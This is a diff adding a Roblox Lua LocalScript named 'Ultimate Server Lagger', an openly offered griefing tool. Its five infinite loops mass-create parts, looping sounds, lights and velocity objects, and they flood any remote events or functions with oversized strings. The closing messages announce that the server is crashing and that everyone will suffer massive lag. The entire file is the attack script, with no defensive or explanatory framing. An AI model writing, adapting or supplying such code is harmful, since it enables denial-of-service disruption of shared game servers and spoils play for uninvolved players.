@@ -1,0 +1,96 @@
+-- 🌪️ ULTIMATE SERVER LAGGER v2.0 🌪️
+-- Place this LocalScript in StarterPlayerScripts
+
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local TweenService = game:GetService("TweenService")
+
+local player = Players.LocalPlayer
+local lagAmount = 500 -- Increase for MORE lag (1000+ = instant crash)
+
+print("🚀 SERVER LAGGER ACTIVATED! 🌪️")
+
+-- 🔥 Method 1: Infinite Part Spam (Most Effective)
+spawn(function()
+    while true do
+        for i = 1, lagAmount do
+            local part = Instance.new("Part")
+            part.Name = "LagPart_" .. tick()
+            part.Size = Vector3.new(1,1,1)
+            part.Material = Enum.Material.Neon
+            part.BrickColor = BrickColor.Random()
+            part.Anchored = true
+            part.CanCollide = false
+            part.Position = Vector3.new(
+                math.random(-500,500),
+                math.random(100,1000),
+                math.random(-500,500)
+            )
+            part.Parent = workspace
+            
+            -- Tween spam for extra lag
+            local tween = TweenService:Create(part, TweenInfo.new(0.1), {Size = Vector3.new(50,50,50)})
+            tween:Play()
+        end
+        wait(0.01)
+    end
+end)
+
+-- 🔥 Method 2: Sound Spam
+spawn(function()
+    while true do
+        for i = 1, 50 do
+            local sound = Instance.new("Sound")
+            sound.SoundId = "rbxasset://sounds/electronicpingshort.wav"
+            sound.Volume = 10
+            sound.Looped = true
+            sound.Parent = workspace
+            sound:Play()
+        end
+        wait(0.05)
+    end
+end)
+
+-- 🔥 Method 3: RemoteEvent Spam (If exists)
+spawn(function()
+    for i = 1, 1000 do
+        pcall(function()
+            ReplicatedStorage:FindFirstChildOfClass("RemoteEvent"):FireServer("lag", string.rep("A", 10000))
+            ReplicatedStorage:FindFirstChildOfClass("RemoteFunction"):InvokeServer("lag", string.rep("A", 10000))
+        end)
+        wait()
+    end
+end)
+
+-- 🔥 Method 4: BodyVelocity Spam
+spawn(function()
+    while true do
+        for _, obj in pairs(workspace:GetDescendants()) do
+            if obj:IsA("BasePart") then
+                local bv = Instance.new("BodyVelocity")
+                bv.MaxForce = Vector3.new(4000,4000,4000)
+                bv.Velocity = Vector3.new(math.random(-100,100), 100, math.random(-100,100))
+                bv.Parent = obj
+            end
+        end
+        wait(0.1)
+    end
+end)
+
+-- 🔥 Method 5: Light Spam
+spawn(function()
+    while true do
+        for i = 1, lagAmount/10 do
+            local light = Instance.new("PointLight")
+            light.Brightness = 10
+            light.Range = 50
+            light.Color = Color3.new(math.random(), math.random(), math.random())
+            light.Parent = workspace
+        end
+        wait(0.1)
+    end
+end)
+
+print("💥 SERVER IS NOW LAGGING/CRASHING! 💥")
+print("⚠️  Everyone will experience MASSIVE lag!")
